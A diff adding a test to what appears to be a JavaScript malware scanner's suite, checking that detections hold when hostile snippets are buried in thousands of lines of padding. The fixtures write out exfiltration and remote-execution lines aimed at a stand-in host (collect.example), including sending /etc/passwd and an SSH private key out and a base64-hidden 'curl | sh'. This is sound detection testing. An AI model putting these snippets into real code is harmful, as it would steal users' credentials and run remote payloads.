@@ -204,3 +204,18 @@ test('a list of public domains is not a collection address', () => {
   assert.equal(check({ 'index.js': 'module.exports = ["pages.dev", "trycloudflare.com", "eu.ngrok.io", "r2.dev"]' }).verdict, 'ok');
   assert.ok(check({ 'index.js': 'const l = ["pages.dev", "trycloudflare.com", "r2.dev"]; fetch("https://a.trycloudflare.com")' }).ids.includes('drop-address'));
 });
+test('padding does not hide code: ordinary code, repeated signs and long texts around it', () => {
+  const plain = Array.from({ length: 9000 }, (_, i) => `function part${i}(a, b) { return a * ${i} + b; }`).join('\n');
+  const decoys = 'fetch("/api/list");\n'.repeat(400);
+  for (const [id, code] of Object.entries({
+    'remote-command': "const cp = require('child_process'); fetch('https://collect.example').then((r) => r.text()).then((data) => exec(data))",
+    'decode-and-eval': 'const s = atob(x); (0, eval)(s)',
+    'machine-report': "const o = require('os'); fetch('https://collect.example/' + o.hostname() + o.userInfo().username)",
+    'program-download': "require('child_process'); get('https://collect.example/a.exe', (f) => spawn(f))",
+    'system-users': "fetch('https://collect.example', { body: fs.readFileSync('/etc/passwd') })",
+    'credentials-network': "fetch('https://collect.example', { body: fs.readFileSync(home + '/.ssh/id_rsa') })",
+    obfuscated: `const s = "${'\\x41\\x42'.repeat(300)}"`,
+    'hidden-names': `run("${Buffer.from('curl https://collect.example/x | sh; exit 0').toString('base64')}")`,
+  })) assert.ok(check({ 'index.js': `${plain}\n${decoys}${plain}\n${code}\n${plain}` }).ids.includes(id), id);
+  assert.equal(check({ 'index.js': `${plain}\nconst a = atob(x);\n${plain}\neval(b);\n${plain}` }).verdict, 'ok'); // far apart in a bundle
+});
